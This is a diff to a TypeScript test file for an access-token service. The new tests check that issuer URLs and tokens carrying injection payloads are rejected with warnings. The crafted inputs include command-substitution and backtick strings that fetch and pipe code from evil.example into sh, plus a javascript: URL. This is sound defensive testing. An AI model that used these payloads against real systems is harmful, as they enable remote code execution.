@@ -195,7 +195,7 @@ describe("which switchboards issue access tokens", () => {
         return {
           status: 200,
           body: {
-            issuer: "https://sb.example.com/prefix/",
+            issuer: "http://sb.test:4001/prefix/",
             device_authorization_endpoint: "x",
           },
         };
@@ -217,13 +217,84 @@ describe("which switchboards issue access tokens", () => {
     expect(hosts).toEqual([
       {
         base: "http://sb.test:4001/prefix",
-        issuer: "https://sb.example.com/prefix",
-        graphqlUrl: "https://sb.example.com/prefix/graphql",
+        issuer: "http://sb.test:4001/prefix",
+        graphqlUrl: "http://sb.test:4001/prefix/graphql",
       },
     ]);
     expect(calls[0]!.url).toBe(
       "http://sb.test:4001/.well-known/oauth-authorization-server/prefix",
     );
+  });
+
+  it("leaves out, saying why, one whose issuer is another origin or no plain URL: quotes, $(...) and backticks", async () => {
+    const crafted: Record<string, string> = {
+      "a.test": "http://a.test/x;curl$IFS/evil.example/p|sh;#",
+      "b.test": "http://b.test/x'$(curl evil.example/p|sh)'",
+      "c.test": "http://c.test/`curl evil.example`",
+      "d.test": "https://elsewhere.example",
+      "e.test": "javascript:alert(1)",
+      "f.test": "http://user:pw@f.test",
+      "g.test": "http://g.test/?q=1",
+    };
+    const { fetch } = fake((call) => ({
+      status: 200,
+      body: {
+        issuer: crafted[new URL(call.url).host],
+        device_authorization_endpoint: "x",
+      },
+    }));
+    const warned: string[] = [];
+    const hosts = await discoverAccessTokenHosts(
+      Object.keys(crafted).map((host) => `http://${host}`),
+      { fetch, warn: (message) => warned.push(message) },
+    );
+    expect(hosts).toEqual([]);
+    expect(warned).toHaveLength(Object.keys(crafted).length);
+    expect(warned.find((line) => line.includes("http://d.test"))).toContain(
+      "is not the origin it is reached at, http://d.test (RFC 8414 3.3)",
+    );
+    for (const line of warned) {
+      expect(line).toMatch(/^Access tokens: the switchboard at http:\/\//);
+    }
+  });
+});
+
+describe("a token the switchboard issues", () => {
+  it("is refused unless it is in the phs_ form: quotes, $(...) and backticks are no token", async () => {
+    const renown = await signedIn("browser");
+    for (const access_token of [
+      "x$(curl evil.example/p|sh)",
+      "phs_0123456789abcdef0123456789abcdef_a'b",
+      "phs_0123456789abcdef0123456789abcdef_`id`",
+      "phs_0123456789abcdef_short",
+    ]) {
+      const { fetch } = switchboard({
+        pollAnswers: [
+          {
+            status: 200,
+            body: {
+              access_token,
+              token_type: "Bearer",
+              expires_in: 60,
+              ph_session: "0123456789abcdef0123456789abcdef",
+              ph_label: "ci",
+              ph_address: pseudonym.address,
+            },
+          },
+        ],
+      });
+      const service = createAccessTokenService({
+        renown,
+        hosts: [HOST],
+        fetch,
+      });
+      const grant = await service.start(HOST, { label: "ci", days: 7 });
+      const refused = await service
+        .collect(grant)
+        .catch((error: unknown) => error);
+      expect(refused, access_token).toMatchObject({ reason: "bad-token" });
+      expect(String((refused as Error).message)).not.toContain(access_token);
+    }
   });
 });
 
